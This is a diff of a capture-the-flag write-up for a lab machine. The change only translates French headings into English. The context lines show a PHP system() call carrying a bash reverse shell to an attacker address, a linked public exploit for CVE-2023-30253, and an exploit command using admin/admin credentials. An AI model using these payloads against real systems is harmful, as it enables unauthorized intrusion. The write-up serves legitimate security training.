@@ -138,7 +138,7 @@ We add it to `/etc/hosts`
 
 <figure><img src="../../../.gitbook/assets/{F8F7304E-7BAE-49E2-BEEB-D9DD176B70FA}.png" alt=""><figcaption></figcaption></figure>
 
-### **Exploitation Manuelle**
+### **Manual Exploitation**
 
 **Creation of a malicious site:**
 
@@ -174,7 +174,7 @@ system($_GET['bash -c "bash -i >%26 /dev/tcp/10.10.14.47/443 0>%261"']);
 
 <figure><img src="../../../.gitbook/assets/{98AECE2A-9CC2-4EE0-891D-B7E8055E9580}.png" alt=""><figcaption></figcaption></figure>
 
-### **Exploitation Automatique**
+### **Automated Exploitation**
 
 {% embed url="https://github.com/Rubikcuv5/cve-2023-30253" %}
 
@@ -202,7 +202,7 @@ python3 exploit.py --url http://crm.board.htb -u admin -p admin -r 10.10.14.47 4
 
 <figure><img src="../../../.gitbook/assets/image (786).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitement de la Terminal
+#### Terminal Stabilization
 
 ```bash
 script /dev/null -c bash
